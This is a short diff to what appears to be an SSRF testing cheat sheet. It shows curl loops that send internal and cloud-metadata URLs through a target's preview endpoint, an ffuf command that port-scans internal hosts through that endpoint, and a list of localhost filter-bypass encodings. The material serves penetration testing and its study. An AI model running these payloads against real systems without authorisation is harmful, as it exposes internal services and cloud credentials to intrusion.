@@ -19,7 +19,7 @@ for u in http://127.0.0.1/ http://localhost:8080/admin http://127.0.0.1:5000/ \
          http://169.254.169.254/latest/meta-data/ http://[::1]/ http://0/ ; do
   echo "== $u"; curl -s -d "url=$u" $T/preview | head -5; done
 ```
-Port scan through it: `ffuf -u $T/preview -X POST -d 'url=http://127.0.0.1:FUZZ/' -w wordlists/fuzz/common-ports.txt -fs <closed_size>`.
+Port scan through it: `ffuf -u $T/preview -X POST -H 'Content-Type: application/x-www-form-urlencoded' -d 'url=http://127.0.0.1:FUZZ/' -w wordlists/fuzz/common-ports.txt -fs <closed_size>`.
 
 ## 3. Filter bypasses (when `127.0.0.1`/`localhost`/`file` blocked)
 `http://2130706433/` (decimal), `http://0x7f000001/`, `http://127.1/`, `http://0.0.0.0/`,
